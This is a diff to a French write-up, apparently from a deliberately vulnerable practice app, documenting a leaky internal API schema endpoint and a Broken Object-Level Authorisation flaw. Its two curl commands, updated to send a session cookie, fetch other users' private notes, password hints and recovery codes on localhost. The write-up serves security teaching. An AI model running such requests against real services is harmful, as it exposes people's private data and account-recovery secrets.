@@ -6,13 +6,18 @@
 Des endpoints fuient des informations internes : un endpoint de schéma/debug
 d’API, et un endpoint d’objet unique qui renvoie des champs privés pour
 **n’importe quel** id d’objet (Broken Object-Level Authorisation).
+Une session est exigée, mais n’importe quel compte connecté suffit.
 
 ## Comment la faille fonctionne
+Un invité est redirigé vers `/login`. Une fois connecté, les deux routes
+répondent :
+
 ```bash
 # 1) Schéma interne : champs modifiables, enum des rôles, et le sink d'injection
-curl -s http://localhost:4942/api/docs-internal
+curl -s -b "session=<session valide>" http://localhost:4942/api/docs-internal
 # 2) BOLA : champs privés pour N'IMPORTE QUEL id
-curl -s http://localhost:4942/api/users/<victim_id>   # private_note, pw_hint, recovery_code
+curl -s -b "session=<session valide>" http://localhost:4942/api/users/<victim_id>
+# private_note, pw_hint, recovery_code
 ```
 `/api/docs-internal` donne à un attaquant la liste des champs de mass
 assignment (faille 08) et le point d’injection des notes (faille 15).
